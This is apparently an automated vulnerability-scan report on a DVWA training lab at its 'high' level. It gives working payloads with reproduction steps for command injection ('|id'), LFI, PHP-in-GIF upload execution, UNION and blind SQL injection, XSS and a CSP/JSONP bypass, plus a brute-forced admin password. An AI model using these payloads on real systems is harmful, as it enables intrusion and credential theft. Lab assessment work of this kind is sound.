@@ -1,0 +1,261 @@
+DVWA PRESCAN level=high target=http://194.247.183.45:8081 session=ses_dbe836996ffeC7lyXgzO9gUxFR
+MODULES 14, FINDINGS 11, REGISTERED 11
+
+FINDINGS
+  [medium] brute_force: Подбор пароля без блокировки и задержки (DVWA brute)
+      endpoint: /vulnerabilities/brute/
+      note: Серия из 7 попыток входа не заблокирована; пароль admin найден (password).
+      evidence: GET http://194.247.183.45:8081/vulnerabilities/brute/?username=admin&password=password&Login=Login&user_token=f5541a0740178716ea17f3e190680467 -> 200 (4501 Б), req=req_2417cb095001NUKmfLdDwdTv5A
+  [high] command_injection: Внедрение команд ОС в модуле exec
+      endpoint: /vulnerabilities/exec/
+      note: Параметр ip=127.0.0.1|id выполнил id: uid=33(www-data).
+      evidence: POST http://194.247.183.45:8081/vulnerabilities/exec/ -> 200 (4235 Б), req=req_2417cb057001CpvvfkLecBTWqt
+  [high] lfi: Локальное включение файла (LFI) в модуле fi
+      endpoint: /vulnerabilities/fi/
+      note: Параметр page=file:///var/www/html/hackable/flags/fi.php включил содержимое файла /var/www/html/hackable/flags/fi.php.
+      evidence: GET http://194.247.183.45:8081/vulnerabilities/fi/?page=file%3A%2F%2F%2Fvar%2Fwww%2Fhtml%2Fhackable%2Fflags%2Ffi.php -> 200 (3604 Б), req=req_2417cb0a9001myjjUdbEMSx2fw
+  [high] unrestricted_upload: Загрузка исполняемого PHP-файла и его выполнение (DVWA upload)
+      endpoint: /vulnerabilities/upload/
+      note: Файл dvwa_probe_1796395019.php.jpg загружен и выполнен по адресу http://194.247.183.45:8081/hackable/uploads/dvwa_probe_1796395019.php.jpg (ответ: DVWA_UPLOAD_OK).
+      evidence: POST http://194.247.183.45:8081/vulnerabilities/upload/ -> 200 (4282 Б), req=req_2417cb0bb001ndDQRsa9f9OXwW
+  [high] sqli: SQL-инъекция через сохранённый в сессии id (DVWA sqli, high)
+      endpoint: /vulnerabilities/sqli/
+      note: session-input.php сохранил id=1' UNION SELECT user,password FROM users-- - в сессии, запрос вернул хеш admin.
+      evidence: GET http://194.247.183.45:8081/vulnerabilities/sqli/ -> 200 (5162 Б), req=req_2417cb0e0001AawelX5RDcPJHL
+  [high] sqli_blind: Слепая SQL-инъекция через cookie id (DVWA sqli_blind, high)
+      endpoint: /vulnerabilities/sqli_blind/
+      note: Cookie id=1' AND '1'='1 → 'User ID exists'; id=1' AND '1'='2 → 404 и 'MISSING'.
+      evidence: GET http://194.247.183.45:8081/vulnerabilities/sqli_blind/ -> 200 (4494 Б), req=req_d4979997fd41acdccdb2be78
+  [medium] xss_reflected: Отражённый XSS в параметре name (DVWA xss_r)
+      endpoint: /vulnerabilities/xss_r/
+      note: Параметр name вернул тег без экранирования: <img src=x onerror=alert('DVWA_XSS_R')>.
+      evidence: GET http://194.247.183.45:8081/vulnerabilities/xss_r/?name=%3Cimg+src%3Dx+onerror%3Dalert%28%27DVWA_XSS_R%27%29%3E -> 200 (4397 Б), req=req_65e410abf2f0d3564de15047
+  [medium] xss_stored: Хранимый XSS в гостевой книге (DVWA xss_s)
+      endpoint: /vulnerabilities/xss_s/
+      note: Тег <img src=x onerror=alert('DVWA_XSS_S')> сохранён в поле txtName и выведен без экранирования.
+      evidence: POST http://194.247.183.45:8081/vulnerabilities/xss_s/ -> 200 (6748 Б), req=req_1beb9b5724325d36ab688c01
+  [medium] csp_jsonp: Обход CSP 'self' через JSONP-эндпоинт (DVWA csp, high)
+      endpoint: /vulnerabilities/csp/source/jsonp.php
+      note: jsonp.php возвращает произвольный callback без экранирования: alert(1)({"answer":"15"}); script-src 'self' разрешает этот скрипт.
+      evidence: GET http://194.247.183.45:8081/vulnerabilities/csp/source/jsonp.php?callback=alert%281%29 -> 200 (25 Б), req=req_2417cb107001g8iGBtudQqldZ7
+  [low] client_validation_bypass: Вычислимый токен вместо секретной фразы (DVWA javascript)
+      endpoint: /vulnerabilities/javascript/
+      note: POST phrase=success&token=ec7ef8687050b6fe803867ea696734c67b541dfafb286a0b1239f42ac5b0aa84 получил "Well done!": high сверяет token с sha256(sha256("XX"+strrev("success"))+"ZZ") = ec7ef8687050b6fe803867ea696734c67b541dfafb286a0b1239f42ac5b0aa84; обе операции есть в клиентском коде.
+      evidence: POST http://194.247.183.45:8081/vulnerabilities/javascript/ -> 200 (4344 Б), req=req_2417cb1660012IhVINr1NvzBGq
+  [low] weak_session_id: Предсказуемый идентификатор сессии md5(счётчик) (DVWA weak_id, high)
+      endpoint: /vulnerabilities/weak_id/
+      note: Set-Cookie: dvwaSession=c4ca4238a0b923820dcc509a6f75849b = md5(1); значение предсказуемо. Ограничение стенда: в Domain указан порт, поэтому клиент cookie не сохраняет.
+      evidence: POST http://194.247.183.45:8081/vulnerabilities/weak_id/ -> 200 (3514 Б), req=req_8b8691f21a02a4951ef1d34f
+
+CHECKS
+  {"module": "brute", "attempts": 7, "found": true, "baseline_denied": true}
+  {"module": "exec", "injection": true, "baseline_clean": true}
+  {"module": "csrf", "token_required": true, "works_with_token": true}
+  {"module": "fi", "lfi": true, "baseline_clean": true}
+  {"module": "upload", "uploaded": true, "executable": true, "file": "dvwa_probe_1796395019.php.jpg", "cleaned": true}
+  {"module": "sqli", "union": true, "via": "session-input", "baseline_clean": false}
+  {"module": "sqli_blind", "boolean_diff": true, "via": "cookie id"}
+  {"module": "xss_r", "reflected": true, "baseline_clean": true}
+  {"module": "xss_s", "stored": true}
+  {"module": "xss_d", "whitelist": true, "status": 302, "location": "?default=English", "payload_reflected": false}
+  {"module": "csp", "header": "script-src 'self';", "jsonp_reflected": true, "include_injected": true}
+  {"module": "javascript", "bypass": true, "token": "ec7ef8687050b6fe803867ea696734c67b541dfafb286a0b1239f42ac5b0aa84", "has_client_validation": false}
+  {"module": "weak_id", "value": "c4ca4238a0b923820dcc509a6f75849b", "predictable_int": 1, "client_accepted_cookie": false}
+  {"module": "captcha", "checked": false, "reason": "reCAPTCHA keys are empty in config/config.inc.php"}
+
+REGISTRATION_PAYLOAD
+[
+  {
+    "title": "Подбор пароля без блокировки и задержки (DVWA brute)",
+    "description": "Модуль Brute Force принимает неограниченное число попыток без задержки, блокировки и CAPTCHA. Пароль администратора подобран за 7 попыток.",
+    "severity": "medium",
+    "cvss_score": 5.3,
+    "cwe_id": "CWE-307",
+    "endpoint": "/vulnerabilities/brute/",
+    "poc": "Запрос GET http://194.247.183.45:8081/vulnerabilities/brute/?username=admin&password=password&Login=Login&user_token=f5541a0740178716ea17f3e190680467; улика req_2417cb095001NUKmfLdDwdTv5A",
+    "evidence_request_ids": [
+      "req_2417cb095001NUKmfLdDwdTv5A"
+    ],
+    "steps_to_reproduce": [
+      "Открыть /vulnerabilities/brute/",
+      "Отправить последовательно 7 паролей",
+      "Убедиться, что блокировки нет и вход выполнен"
+    ]
+  },
+  {
+    "title": "Внедрение команд ОС в модуле exec",
+    "description": "Поле ping подставляет пользовательский ввод в shell. Чёрный список high сравнивает '| ' с пробелом, поэтому '|id' без пробела проходит и выполняет произвольную команду от www-data.",
+    "severity": "high",
+    "cvss_score": 9.8,
+    "cwe_id": "CWE-78",
+    "endpoint": "/vulnerabilities/exec/",
+    "poc": "Запрос POST http://194.247.183.45:8081/vulnerabilities/exec/; улика req_2417cb057001CpvvfkLecBTWqt",
+    "evidence_request_ids": [
+      "req_2417cb057001CpvvfkLecBTWqt"
+    ],
+    "steps_to_reproduce": [
+      "Открыть /vulnerabilities/exec/",
+      "Ввести ip=127.0.0.1|id",
+      "Нажать Submit",
+      "В ответе появляется вывод команды id"
+    ]
+  },
+  {
+    "title": "Локальное включение файла (LFI) в модуле fi",
+    "description": "Параметр page передаётся в include(). На high стоит проверка fnmatch('file*'), но обёртка file:// ей удовлетворяет и включает локальный файл; чтение подтверждено содержимым hackable/flags/fi.php.",
+    "severity": "high",
+    "cvss_score": 8.8,
+    "cwe_id": "CWE-98",
+    "endpoint": "/vulnerabilities/fi/",
+    "poc": "Запрос GET http://194.247.183.45:8081/vulnerabilities/fi/?page=file%3A%2F%2F%2Fvar%2Fwww%2Fhtml%2Fhackable%2Fflags%2Ffi.php; улика req_2417cb0a9001myjjUdbEMSx2fw",
+    "evidence_request_ids": [
+      "req_2417cb0a9001myjjUdbEMSx2fw"
+    ],
+    "steps_to_reproduce": [
+      "Открыть /vulnerabilities/fi/",
+      "Передать page=file:///var/www/html/hackable/flags/fi.php",
+      "В ответе появляется содержимое файла (цитаты из fi.php)"
+    ]
+  },
+  {
+    "title": "Загрузка исполняемого PHP-файла и его выполнение (DVWA upload)",
+    "description": "Модуль принимает файл с расширением .php без проверки типа и кладёт его в доступную по HTTP директорию hackable/uploads, что даёт выполнение кода.",
+    "severity": "high",
+    "cvss_score": 9.8,
+    "cwe_id": "CWE-434",
+    "endpoint": "/vulnerabilities/upload/",
+    "poc": "Запрос POST http://194.247.183.45:8081/vulnerabilities/upload/; улика req_2417cb0bb001ndDQRsa9f9OXwW",
+    "evidence_request_ids": [
+      "req_2417cb0bb001ndDQRsa9f9OXwW"
+    ],
+    "steps_to_reproduce": [
+      "Открыть /vulnerabilities/upload/",
+      "Загрузить dvwa_probe_1796395019.php.jpg с содержимым GIF89a\u0001\u0000\u0001\u0000\u0000\u0000\u0000\u0000\u0000ÿÿÿ!\f\u0000\u0000\u0000\u0000\u0000,\u0000\u0000\u0000\u0000\u0001\u0000\u0001\u0000\u0000\u0002\u0002D\u0001\u0000;<?php echo 'DVWA_UPLOAD_OK'; ?>",
+      "Открыть http://194.247.183.45:8081/hackable/uploads/dvwa_probe_1796395019.php.jpg",
+      "PHP-код выполняется"
+    ]
+  },
+  {
+    "title": "SQL-инъекция через сохранённый в сессии id (DVWA sqli, high)",
+    "description": "high переносит ввод в $_SESSION['id'] без проверки, а затем подставляет его в SQL-запрос. UNION SELECT по таблице users раскрывает хеши паролей.",
+    "severity": "high",
+    "cvss_score": 9.8,
+    "cwe_id": "CWE-89",
+    "endpoint": "/vulnerabilities/sqli/",
+    "poc": "Запрос GET http://194.247.183.45:8081/vulnerabilities/sqli/; улика req_2417cb0e0001AawelX5RDcPJHL",
+    "evidence_request_ids": [
+      "req_2417cb0e0001AawelX5RDcPJHL"
+    ],
+    "steps_to_reproduce": [
+      "Открыть /vulnerabilities/sqli/session-input.php",
+      "Отправить id=1' UNION SELECT user,password FROM users-- -",
+      "Открыть /vulnerabilities/sqli/",
+      "В таблице выводятся логины и MD5-хеши паролей"
+    ]
+  },
+  {
+    "title": "Слепая SQL-инъекция через cookie id (DVWA sqli_blind, high)",
+    "description": "high берёт id из cookie и подставляет его в SQL-запрос; различие ответов позволяет побайтово извлекать данные boolean-based инъекцией.",
+    "severity": "high",
+    "cvss_score": 8.8,
+    "cwe_id": "CWE-89",
+    "endpoint": "/vulnerabilities/sqli_blind/",
+    "poc": "Запрос GET http://194.247.183.45:8081/vulnerabilities/sqli_blind/; улика req_d4979997fd41acdccdb2be78",
+    "evidence_request_ids": [
+      "req_d4979997fd41acdccdb2be78"
+    ],
+    "steps_to_reproduce": [
+      "Установить cookie id=1' AND '1'='1",
+      "Открыть /vulnerabilities/sqli_blind/",
+      "Установить cookie id=1' AND '1'='2",
+      "Ответ меняется на 404 и 'MISSING'"
+    ]
+  },
+  {
+    "title": "Отражённый XSS в параметре name (DVWA xss_r)",
+    "description": "Значение параметра name выводится в <pre> без HTML-экранирования, поэтому JavaScript исполняется в контексте сайта. На high фильтр вырезает только <script>, а <img onerror>/<svg onload> проходят.",
+    "severity": "medium",
+    "cvss_score": 6.1,
+    "cwe_id": "CWE-79",
+    "endpoint": "/vulnerabilities/xss_r/",
+    "poc": "Запрос GET http://194.247.183.45:8081/vulnerabilities/xss_r/?name=%3Cimg+src%3Dx+onerror%3Dalert%28%27DVWA_XSS_R%27%29%3E; улика req_65e410abf2f0d3564de15047",
+    "evidence_request_ids": [
+      "req_65e410abf2f0d3564de15047"
+    ],
+    "steps_to_reproduce": [
+      "Открыть /vulnerabilities/xss_r/?name=<img src=x onerror=alert('DVWA_XSS_R')>",
+      "Тег попадает в ответ без экранирования и исполняется"
+    ]
+  },
+  {
+    "title": "Хранимый XSS в гостевой книге (DVWA xss_s)",
+    "description": "Сообщение гостевой книги сохраняется в БД и выводится без экранирования. На high фильтр вырезает только <script>, поэтому <img onerror>/<svg onload> в поле имени сохраняются и исполняются у любого посетителя страницы.",
+    "severity": "medium",
+    "cvss_score": 6.1,
+    "cwe_id": "CWE-79",
+    "endpoint": "/vulnerabilities/xss_s/",
+    "poc": "Запрос POST http://194.247.183.45:8081/vulnerabilities/xss_s/; улика req_1beb9b5724325d36ab688c01",
+    "evidence_request_ids": [
+      "req_1beb9b5724325d36ab688c01"
+    ],
+    "steps_to_reproduce": [
+      "Открыть /vulnerabilities/xss_s/",
+      "Ввести имя и сообщение <img src=x onerror=alert('DVWA_XSS_S')>",
+      "Нажать Sign Guestbook",
+      "Тег сохраняется и выводится в списке сообщений"
+    ]
+  },
+  {
+    "title": "Обход CSP 'self' через JSONP-эндпоинт (DVWA csp, high)",
+    "description": "CSP разрешает только 'self', но на том же origin есть JSONP-эндпоинт, который отражает callback без проверки. Это позволяет выполнить произвольный JS в обход политики.",
+    "severity": "medium",
+    "cvss_score": 6.1,
+    "cwe_id": "CWE-79",
+    "endpoint": "/vulnerabilities/csp/source/jsonp.php",
+    "poc": "Запрос GET http://194.247.183.45:8081/vulnerabilities/csp/source/jsonp.php?callback=alert%281%29; улика req_2417cb107001g8iGBtudQqldZ7",
+    "evidence_request_ids": [
+      "req_2417cb107001g8iGBtudQqldZ7"
+    ],
+    "steps_to_reproduce": [
+      "Открыть /vulnerabilities/csp/source/jsonp.php?callback=alert(1)",
+      "Убедиться, что callback отражён в теле",
+      "Вставить в include <script src=\"source/jsonp.php?callback=alert(1)\"></script>",
+      "Скрипт того же origin разрешён CSP и выполняется"
+    ]
+  },
+  {
+    "title": "Вычислимый токен вместо секретной фразы (DVWA javascript)",
+    "description": "Проверка фразы выполняется на клиенте, а ожидаемый token вычисляется из открытого алгоритма; прямой POST с вычисленным token обходит проверку.",
+    "severity": "low",
+    "cvss_score": 3.7,
+    "cwe_id": "CWE-602",
+    "endpoint": "/vulnerabilities/javascript/",
+    "poc": "Запрос POST http://194.247.183.45:8081/vulnerabilities/javascript/; улика req_2417cb1660012IhVINr1NvzBGq",
+    "evidence_request_ids": [
+      "req_2417cb1660012IhVINr1NvzBGq"
+    ],
+    "steps_to_reproduce": [
+      "Открыть /vulnerabilities/javascript/",
+      "Вычислить token по алгоритму из JS",
+      "Отправить POST phrase=success&token=ec7ef8687050b6fe803867ea696734c67b541dfafb286a0b1239f42ac5b0aa84",
+      "Страница сообщает \"Well done!\""
+    ]
+  },
+  {
+    "title": "Предсказуемый идентификатор сессии md5(счётчик) (DVWA weak_id, high)",
+    "description": "Идентификатор — md5 от инкрементного счётчика, поэтому его можно предсказать. На этом стенде cookie отбрасывается клиентом из-за порта в атрибуте Domain, поэтому практическая эксплуатация не подтверждена.",
+    "severity": "low",
+    "cvss_score": 3.7,
+    "cwe_id": "CWE-330",
+    "endpoint": "/vulnerabilities/weak_id/",
+    "poc": "Запрос POST http://194.247.183.45:8081/vulnerabilities/weak_id/; улика req_8b8691f21a02a4951ef1d34f",
+    "evidence_request_ids": [
+      "req_8b8691f21a02a4951ef1d34f"
+    ],
+    "steps_to_reproduce": [
+      "Открыть /vulnerabilities/weak_id/",
+      "Нажать Generate",
+      "Set-Cookie содержит md5(1), md5(2), ..."
+    ]
+  }
+]
